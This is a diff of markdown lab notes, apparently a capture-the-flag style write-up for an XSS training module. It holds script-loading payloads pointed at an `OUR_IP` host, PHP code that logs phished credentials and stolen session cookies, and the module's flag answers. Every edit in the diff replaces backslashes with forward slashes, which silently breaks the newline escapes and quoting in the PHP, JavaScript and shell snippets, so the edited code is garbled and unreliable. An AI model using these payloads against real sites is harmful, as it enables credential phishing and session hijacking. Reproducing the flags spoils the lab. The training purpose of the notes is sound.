@@ -1,4 +1,4 @@
----
+﻿---
 icon: code
 ---
 
@@ -207,7 +207,7 @@ We can now inject this JavaScript code using our XSS payload (i.e., instead of r
 
 We can see that the URL field is still displayed, which defeats our line of "`Please login to continue`". So, to encourage the victim to use the login form, we should remove the URL field, such that they may think that they have to log in to be able to use the page. To do so, we can use the JavaScript function `document.getElementById().remove()` function.
 
-To find the `id` of the HTML element we want to remove, we can open the `Page Inspector Picker` by clicking \[`CTRL+SHIFT+C`] and then clicking on the element we need:
+To find the `id` of the HTML element we want to remove, we can open the `Page Inspector Picker` by clicking /[`CTRL+SHIFT+C`] and then clicking on the element we need:
 
 <figure><img src="https://academy.hackthebox.com/storage/modules/103/xss_page_inspector_picker.jpg" alt=""><figcaption></figcaption></figure>
 
@@ -285,7 +285,7 @@ Code: php
 <?php
 if (isset($_GET['username']) && isset($_GET['password'])) {
     $file = fopen("creds.txt", "a+");
-    fputs($file, "Username: {$_GET['username']} | Password: {$_GET['password']}\n");
+    fputs($file, "Username: {$_GET['username']} | Password: {$_GET['password']}/n");
     header("Location: http://SERVER_IP/phishing/index.php");
     fclose($file);
     exit();
@@ -352,7 +352,7 @@ we send the url to send.php
 
 <figure><img src="../../../../../.gitbook/assets/image (44).png" alt=""><figcaption></figcaption></figure>
 
-* HTB{r3f13c73d\_cr3d5\_84ck\_2\_m3}
+* HTB{r3f13c73d/_cr3d5/_84ck/_2/_m3}
 
 </details>
 
@@ -417,7 +417,7 @@ Code: html
 <script src=http://OUR_IP></script>
 '><script src=http://OUR_IP></script>
 "><script src=http://OUR_IP></script>
-javascript:eval('var a=document.createElement(\'script\');a.src=\'http://OUR_IP\';document.body.appendChild(a)')
+javascript:eval('var a=document.createElement(/'script/');a.src=/'http://OUR_IP/';document.body.appendChild(a)')
 <script>function b(){eval(this.responseText)};a=new XMLHttpRequest();a.addEventListener("load", b);a.open("GET", "//OUR_IP");a.send();</script>
 <script>$.getScript("http://OUR_IP")</script>
 ```
@@ -495,7 +495,7 @@ if (isset($_GET['c'])) {
     foreach ($list as $key => $value) {
         $cookie = urldecode($value);
         $file = fopen("cookies.txt", "a+");
-        fputs($file, "Victim IP: {$_SERVER['REMOTE_ADDR']} | Cookie: {$cookie}\n");
+        fputs($file, "Victim IP: {$_SERVER['REMOTE_ADDR']} | Cookie: {$cookie}/n");
         fclose($file);
     }
 }
@@ -531,7 +531,7 @@ Once we set our cookie, we can refresh the page and we will get access as the vi
 {% code overflow="wrap" %}
 ```bash
 mkdir /tmp/xss && cd /tmp/xss
-echo "<?php if (isset(\$_GET['c'])) { \$file = fopen('log.txt', 'a+'); fputs(\$file, 'Cookie: ' . \$_GET['c'] . \"\n\"); fclose(\$file); } ?>" > index.php
+echo "<?php if (isset(/$_GET['c'])) { /$file = fopen('log.txt', 'a+'); fputs(/$file, 'Cookie: ' . /$_GET['c'] . /"/n/"); fclose(/$file); } ?>" > index.php
 sudo php -S 0.0.0.0:80
 ```
 {% endcode %}
@@ -550,6 +550,6 @@ curl -s -b "cookie=c00k1355h0u1d8353cu23d" http://10.129.234.166/hijacking/login
 ```
 {% endcode %}
 
-* HTB{4lw4y5\_53cur3\_y0ur\_c00k135}
+* HTB{4lw4y5/_53cur3/_y0ur/_c00k135}
 
 </details>
